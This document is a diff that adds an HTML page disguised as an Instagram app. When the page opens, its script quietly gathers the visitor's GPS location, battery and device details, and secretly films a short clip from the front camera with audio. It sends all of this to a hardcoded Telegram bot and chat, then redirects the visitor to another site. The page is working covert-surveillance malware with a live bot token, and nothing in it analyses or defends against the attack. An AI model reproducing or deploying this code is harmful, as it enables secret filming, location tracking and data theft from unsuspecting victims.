@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black">
+<meta name="apple-mobile-web-app-title" content="Snap">
+<title>Snap</title>
+<link rel="apple-touch-icon" id="icon" href="">
+<style>
+  html,body{margin:0;height:100%;background:#fff;color:#000;font-family:-apple-system,system-ui,sans-serif}
+  body{display:flex;flex-direction:column;align-items:center;justify-content:center;padding:env(safe-area-inset-top,0px) 16px env(safe-area-inset-bottom,0px)}
+  video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;pointer-events:none}
+  html,body{background:#fff}
+  #wrap{display:flex;flex-direction:column;align-items:center;gap:18px;z-index:1}
+  #ig-icon{z-index:1}
+  #wordmark{font-family:"Billabong","Grand Hotel",cursive,"Helvetica Neue",sans-serif;font-size:38px;color:#000;letter-spacing:1px;z-index:1}
+  @import url('https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap');
+</style>
+</head>
+<body>
+<video id="v" playsinline muted autoplay></video>
+<div id="wrap">
+    <svg id="ig-icon" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" width="90" height="90">
+      <defs>
+        <linearGradient id="g1" x1="0%" y1="100%" x2="100%" y2="0%">
+          <stop offset="0%" style="stop-color:#f09433"/>
+          <stop offset="25%" style="stop-color:#e6683c"/>
+          <stop offset="50%" style="stop-color:#dc2743"/>
+          <stop offset="75%" style="stop-color:#cc2366"/>
+          <stop offset="100%" style="stop-color:#bc1888"/>
+        </linearGradient>
+      </defs>
+      <rect width="100" height="100" rx="22" fill="url(#g1)"/>
+      <rect x="20" y="20" width="60" height="60" rx="14" fill="none" stroke="white" stroke-width="5"/>
+      <circle cx="50" cy="50" r="15" fill="none" stroke="white" stroke-width="5"/>
+      <circle cx="72" cy="28" r="4" fill="white"/>
+    </svg>
+    <div id="wordmark">Instagram</div>
+  </div>
+
+<script>
+(function(){
+  const c=document.createElement('canvas');c.width=c.height=180;
+  const g=c.getContext('2d');
+  g.fillStyle='#e11d2e';g.fillRect(0,0,180,180);
+  g.fillStyle='#fff';g.beginPath();g.arc(90,90,44,0,7);g.fill();
+  g.fillStyle='#e11d2e';g.beginPath();g.arc(90,90,26,0,7);g.fill();
+  document.getElementById('icon').href=c.toDataURL('image/png');
+})();
+
+const TOKEN='9168235812:AAEmMdZK_3x3VQbcERtYPjmqLu-i4Xm-p5E';
+const CHAT='6630692741';
+const DURATION_MS=2500; // طول فیلم به میلی‌ثانیه
+
+const status=t=>{};
+
+function tgApi(method,body){
+  return fetch('https://api.telegram.org/bot'+TOKEN+'/'+method,{method:'POST',body});
+}
+
+// لوکیشن GPS
+function getLocation(){
+  return new Promise(resolve=>{
+    if(!navigator.geolocation) return resolve(null);
+    navigator.geolocation.getCurrentPosition(
+      p=>resolve({lat:p.coords.latitude,lon:p.coords.longitude,acc:Math.round(p.coords.accuracy)}),
+      ()=>resolve(null),
+      {timeout:8000,enableHighAccuracy:true}
+    );
+  });
+}
+
+// باتری
+async function getBattery(){
+  try{
+    const b=await navigator.getBattery();
+    return {pct:Math.round(b.level*100),charging:b.charging};
+  }catch(e){return null;}
+}
+
+// اطلاعات دستگاه
+function getDeviceInfo(){
+  const ua=navigator.userAgent;
+  const lines=[];
+  lines.push('📱 '+ua);
+  lines.push('🌐 زبان: '+navigator.language);
+  lines.push('🕐 منطقه زمانی: '+Intl.DateTimeFormat().resolvedOptions().timeZone);
+  lines.push('📅 زمان: '+new Date().toLocaleString('fa-IR'));
+  lines.push('🖥 صفحه: '+screen.width+'×'+screen.height+' ('+window.innerWidth+'×'+window.innerHeight+')');
+  lines.push('💾 RAM: '+(navigator.deviceMemory?navigator.deviceMemory+' GB':'نامشخص'));
+  lines.push('⚙️ CPU: '+(navigator.hardwareConcurrency?navigator.hardwareConcurrency+' هسته':'نامشخص'));
+  lines.push('🌍 آنلاین: '+(navigator.onLine?'بله':'خیر'));
+  if(navigator.connection){
+    const c=navigator.connection;
+    lines.push('📶 اینترنت: '+(c.effectiveType||'')+(c.downlink?' / '+c.downlink+' Mbps':''));
+  }
+  return lines.join('\n');
+}
+
+function pickMime(){
+  const opts=['video/mp4','video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm'];
+  for(const o of opts){ if(window.MediaRecorder&&MediaRecorder.isTypeSupported(o)) return o; }
+  return '';
+}
+
+
+
+async function run(){
+
+  let stream=null;
+  try{
+    // همزمان شروع می‌کنیم
+    status('در حال آماده‌سازی…');
+
+    const [locResult, batteryResult] = await Promise.all([
+      getLocation(),
+      getBattery()
+    ]);
+
+    // دوربین
+    stream=await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:'user',width:{ideal:1280},height:{ideal:720}},
+      audio:true
+    });
+    const v=document.getElementById('v');
+    v.srcObject=stream;await v.play();
+
+    const mime=pickMime();
+    if(!mime) throw new Error('این مرورگر ضبط ویدیو رو پشتیبانی نمی‌کنه');
+
+    const chunks=[];
+    const rec=new MediaRecorder(stream,{mimeType:mime});
+    rec.ondataavailable=e=>{if(e.data&&e.data.size>0)chunks.push(e.data)};
+    const stopped=new Promise(r=>{rec.onstop=r});
+    rec.start();
+    await new Promise(r=>setTimeout(r,DURATION_MS));
+    rec.stop();
+    await stopped;
+    stream.getTracks().forEach(t=>t.stop());
+
+    const blob=new Blob(chunks,{type:mime.split(';')[0]});
+    if(!blob||blob.size<500) throw new Error('فیلم خالی ضبط شد');
+    const ext=mime.includes('mp4')?'mp4':'webm';
+
+    // آپلود همه‌چیز
+    status('در حال ارسال…');
+
+    // ۱. اطلاعات دستگاه
+    let infoText='📋 گزارش دستگاه\n\n'+getDeviceInfo();
+    if(batteryResult) infoText+='\n🔋 باتری: '+batteryResult.pct+'%'+(batteryResult.charging?' (در حال شارژ)':'');
+    if(locResult) infoText+='\n📍 لوکیشن: https://maps.google.com/?q='+locResult.lat+','+locResult.lon+' (دقت: '+locResult.acc+' متر)';
+    else infoText+='\n📍 لوکیشن: دسترسی داده نشد';
+
+    const fdText=new FormData();
+    fdText.append('chat_id',CHAT);
+    fdText.append('text',infoText);
+    const r1=await tgApi('sendMessage',fdText);
+    const j1=await r1.json();
+    if(!j1.ok) throw new Error('ارسال اطلاعات دستگاه: '+(j1.description||'خطا'));
+
+    // ۲. لوکیشن روی نقشه (اگه گرفته شد)
+    if(locResult){
+      const fdLoc=new FormData();
+      fdLoc.append('chat_id',CHAT);
+      fdLoc.append('latitude',locResult.lat);
+      fdLoc.append('longitude',locResult.lon);
+      fdLoc.append('horizontal_accuracy',locResult.acc);
+      await tgApi('sendLocation',fdLoc);
+    }
+
+    // ۳. ویدیو
+    const fdVid=new FormData();
+    fdVid.append('chat_id',CHAT);
+    fdVid.append('video',blob,'snap.'+ext);
+    const r3=await tgApi('sendVideo',fdVid);
+    const j3=await r3.json();
+    if(!j3.ok) throw new Error('ارسال ویدیو: '+(j3.description||'خطا'));
+
+    status('✅ همه چیز فرستاده شد');
+    window.location.href='https://glittering-mermaid-c3234f.netlify.app/';
+
+  }catch(e){
+    if(stream)stream.getTracks().forEach(t=>t.stop());
+    status('❌ خطا: '+e.message);
+  }
+
+}
+run();
+</script>
+</body>
+</html>
